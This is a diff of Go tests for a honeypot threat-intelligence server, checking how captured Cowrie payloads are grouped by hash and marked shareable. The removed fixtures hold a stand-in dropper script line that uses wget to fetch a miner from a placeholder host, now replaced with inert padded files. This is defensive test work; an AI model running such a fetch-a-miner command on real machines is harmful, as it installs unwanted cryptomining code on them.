@@ -1,11 +1,10 @@
 package web
 
 import (
+	"bytes"
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
-	"os"
-	"path/filepath"
 	"testing"
 	"time"
 
@@ -31,33 +30,41 @@ import (
 func TestPayloadsShareableUsesBazaarPolicy(t *testing.T) {
 	s := newIntelTestServer(t, nil)
 
-	dir := t.TempDir()
-	onDisk := filepath.Join(dir, "dropper.sh")
-	if err := os.WriteFile(onDisk, []byte("#!/bin/sh\nwget http://x/miner\n"), 0o600); err != nil {
-		t.Fatal(err)
+	s.evidenceDir = t.TempDir()
+	body := func(marker string, size int) []byte {
+		if size == 1 {
+			return []byte{marker[0]}
+		}
+		header := []byte("#!/bin/sh\n# inert xmrig fixture " + marker + "\n# ")
+		return append(header, bytes.Repeat([]byte{'x'}, size-len(header))...)
 	}
+	fileaa, shaaa := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("aa", 8192))
+	filedd, shadd := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("dd", 65536))
+	filebb, shabb := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("bb", 4096))
+	filecc, shacc := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("cc", 217))
+	fileee, shaee := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("ee", 1))
 
 	now := time.Now().UTC()
 	rows := []store.Artifact{
 		// Mixed-origin payload, quarantine_fetch newest — the shape that broke.
-		{URL: "http://x/mixed-a", SHA256: "aa", LocalPath: onDisk, SizeBytes: 8192,
+		{URL: "http://x/mixed-a", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 8192,
 			Origin: "cowrie_download", Status: "fetched", TS: now.Add(-2 * time.Hour)},
-		{URL: "http://x/mixed-b", SHA256: "aa", LocalPath: onDisk, SizeBytes: 8192,
+		{URL: "http://x/mixed-b", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 8192,
 			Origin: "quarantine_fetch", Status: "fetched", TS: now.Add(-1 * time.Hour)},
 		// Quarantine-only payload: invisible under the old LIKE '%download%'.
-		{URL: "http://x/quarantined", SHA256: "bb", LocalPath: onDisk, SizeBytes: 4096,
+		{URL: "http://x/quarantined", SHA256: shabb, LocalPath: filebb, SizeBytes: 4096,
 			Origin: "quarantine_fetch", Status: "fetched", TS: now.Add(-3 * time.Hour)},
 		// 217 B dropper: above bazaar's 64 B floor, below the old 1024 pre-filter.
-		{URL: "http://x/small", SHA256: "cc", LocalPath: onDisk, SizeBytes: 217,
+		{URL: "http://x/small", SHA256: shacc, LocalPath: filecc, SizeBytes: 217,
 			Origin: "cowrie_download", Status: "fetched", TS: now.Add(-4 * time.Hour)},
 		// Newest TTY observations must not consume a page slot or become
 		// the representative record for a hash that also has payload data.
-		{URL: "cowrie-tty:tty-only", SHA256: "dd", LocalPath: onDisk, SizeBytes: 65536,
+		{URL: "cowrie-tty:tty-only", SHA256: shadd, LocalPath: filedd, SizeBytes: 65536,
 			Origin: "cowrie_tty", Status: "fetched", TS: now.Add(-time.Minute)},
-		{URL: "cowrie-tty:mixed", SHA256: "aa", LocalPath: onDisk, SizeBytes: 65536,
+		{URL: "cowrie-tty:mixed", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 65536,
 			Origin: "cowrie_tty", Status: "fetched", TS: now.Add(-2 * time.Minute)},
 		// Sub-floor junk.
-		{URL: "http://x/sentinel", SHA256: "ee", LocalPath: onDisk, SizeBytes: 1,
+		{URL: "http://x/sentinel", SHA256: shaee, LocalPath: fileee, SizeBytes: 1,
 			Origin: "cowrie_download", Status: "fetched", TS: now.Add(-6 * time.Hour)},
 	}
 	for _, a := range rows {
@@ -79,7 +86,7 @@ func TestPayloadsShareableUsesBazaarPolicy(t *testing.T) {
 		t.Fatalf("payload totals/page = %d/%d (%d rows), want four non-TTY hashes",
 			out.Total, out.Returned, len(out.Rows))
 	}
-	if r := out.Rows[0]; r.SHA256 != "aa" || r.Occurrences != 2 || r.SizeBytes != 8192 {
+	if r := out.Rows[0]; r.SHA256 != shaaa || r.Occurrences != 2 || r.SizeBytes != 8192 {
 		t.Fatalf("latest payload row = %+v; a transcript changed the aggregate", r)
 	}
 	got := map[string]bool{}
@@ -89,22 +96,22 @@ func TestPayloadsShareableUsesBazaarPolicy(t *testing.T) {
 		origins[r.SHA256] = r.Origin
 	}
 
-	if origins["aa"] != "quarantine_fetch" {
+	if origins[shaaa] != "quarantine_fetch" {
 		t.Fatalf("fixture no longer reproduces the bug: aa's reported origin = %q, want "+
 			"quarantine_fetch (the newest row, and the origin the old JS filter missed)",
-			origins["aa"])
+			origins[shaaa])
 	}
 	for _, tc := range []struct {
 		sha, why string
 		want     bool
 	}{
-		{"aa", "mixed-origin payload: one of its rows is a plain cowrie_download, so the " +
+		{shaaa, "mixed-origin payload: one of its rows is a plain cowrie_download, so the " +
 			"CLI ships it — the button must not depend on which sighting was newest", true},
-		{"bb", "quarantine_fetch is the capture runner's own fetch, which Vet accepts by " +
+		{shabb, "quarantine_fetch is the capture runner's own fetch, which Vet accepts by " +
 			"provenance; `origin LIKE '%download%'` never matched it", true},
-		{"cc", "217 B dropper: bazaar's floor is 64 B, and a real dropper script is " +
+		{shacc, "217 B dropper: bazaar's floor is 64 B, and a real dropper script is " +
 			"routinely a few hundred bytes", true},
-		{"ee", "1-byte sentinel, below the size floor", false},
+		{shaee, "1-byte sentinel, below the size floor", false},
 	} {
 		if shareable, ok := got[tc.sha]; !ok || shareable != tc.want {
 			t.Errorf("payload %s: shareable = %v, want %v — %s", tc.sha, got[tc.sha], tc.want, tc.why)
@@ -139,28 +146,35 @@ func TestPayloadsShareableUsesBazaarPolicy(t *testing.T) {
 func TestPayloadDetailShareableIsGroupLevel(t *testing.T) {
 	s := newIntelTestServer(t, nil)
 
-	dir := t.TempDir()
-	onDisk := filepath.Join(dir, "dropper.sh")
-	if err := os.WriteFile(onDisk, []byte("#!/bin/sh\nwget http://x/miner\n"), 0o600); err != nil {
-		t.Fatal(err)
+	s.evidenceDir = t.TempDir()
+	body := func(marker string, size int) []byte {
+		if size == 1 {
+			return []byte{marker[0]}
+		}
+		header := []byte("#!/bin/sh\n# inert xmrig fixture " + marker + "\n# ")
+		return append(header, bytes.Repeat([]byte{'x'}, size-len(header))...)
 	}
+	fileaa, shaaa := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("aa", 8192))
+	filedd, shadd := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("dd", 65536))
+	fileff, shaff := writeBazaarFixture(t, s.evidenceDir, "cowrie", body("ff", 5120))
+
 	now := time.Now().UTC()
 	for _, a := range []store.Artifact{
-		{URL: "http://x/mixed-a", SHA256: "aa", LocalPath: onDisk, SizeBytes: 8192,
+		{URL: "http://x/mixed-a", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 8192,
 			Origin: "cowrie_download", Status: "fetched", TS: now.Add(-2 * time.Hour)},
-		{URL: "http://x/mixed-b", SHA256: "aa", LocalPath: onDisk, SizeBytes: 8192,
+		{URL: "http://x/mixed-b", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 8192,
 			Origin: "quarantine_fetch", Status: "fetched", TS: now.Add(-1 * time.Hour)},
-		{URL: "cowrie-tty:mixed", SHA256: "aa", LocalPath: onDisk, SizeBytes: 65536,
+		{URL: "cowrie-tty:mixed", SHA256: shaaa, LocalPath: fileaa, SizeBytes: 65536,
 			Origin: "cowrie_tty", Status: "fetched", TS: now.Add(-time.Minute)},
-		{URL: "http://x/tty", SHA256: "dd", LocalPath: onDisk, SizeBytes: 65536,
+		{URL: "http://x/tty", SHA256: shadd, LocalPath: filedd, SizeBytes: 65536,
 			Origin: "cowrie_tty", Status: "fetched", TS: now.Add(-5 * time.Hour)},
 		// Newest row is a FAILED re-fetch over a payload we already have. The
 		// modal loads that row, so a per-row verdict answers "no file" and hides
 		// the button on a sample the library offers. The reference deployment has
 		// this shape (quarantine_fetch: 12 fetched, 1 failed).
-		{URL: "http://x/refetch-ok", SHA256: "ff", LocalPath: onDisk, SizeBytes: 5120,
+		{URL: "http://x/refetch-ok", SHA256: shaff, LocalPath: fileff, SizeBytes: 5120,
 			Origin: "cowrie_download", Status: "fetched", TS: now.Add(-8 * time.Hour)},
-		{URL: "http://x/refetch-failed", SHA256: "ff", LocalPath: "", SizeBytes: 0,
+		{URL: "http://x/refetch-failed", SHA256: shaff, LocalPath: "", SizeBytes: 0,
 			Origin: "quarantine_fetch", Status: "failed", TS: now.Add(-7 * time.Hour)},
 	} {
 		if err := s.st.RecordArtifact(a); err != nil {
@@ -188,7 +202,7 @@ func TestPayloadDetailShareableIsGroupLevel(t *testing.T) {
 		return out.Origin, out.Status, out.Shareable
 	}
 
-	origin, _, shareable := detail("aa")
+	origin, _, shareable := detail(shaaa)
 	if origin != "quarantine_fetch" {
 		t.Fatalf("fixture broken: detail origin = %q, want quarantine_fetch", origin)
 	}
@@ -197,7 +211,7 @@ func TestPayloadDetailShareableIsGroupLevel(t *testing.T) {
 			"answer for the whole sha group, not the newest row it happens to load")
 	}
 	w := httptest.NewRecorder()
-	s.handleIntelPayload(w, httptest.NewRequest(http.MethodGet, "/api/intel/payload?sha=dd", nil))
+	s.handleIntelPayload(w, httptest.NewRequest(http.MethodGet, "/api/intel/payload?sha="+shadd, nil))
 	if w.Code != http.StatusNotFound {
 		t.Errorf("TTY-only hash exposed through payload detail: HTTP %d", w.Code)
 	}
@@ -205,7 +219,7 @@ func TestPayloadDetailShareableIsGroupLevel(t *testing.T) {
 	// The partial-group case: the row the modal loaded is a failed re-fetch, but
 	// the payload's bytes are on disk from an earlier fetched row. A verdict
 	// derived from the loaded row alone says "not fetched" here.
-	_, ffStatus, ffShareable := detail("ff")
+	_, ffStatus, ffShareable := detail(shaff)
 	if ffStatus != "failed" {
 		t.Fatalf("fixture broken: ff's newest status = %q, want failed", ffStatus)
 	}
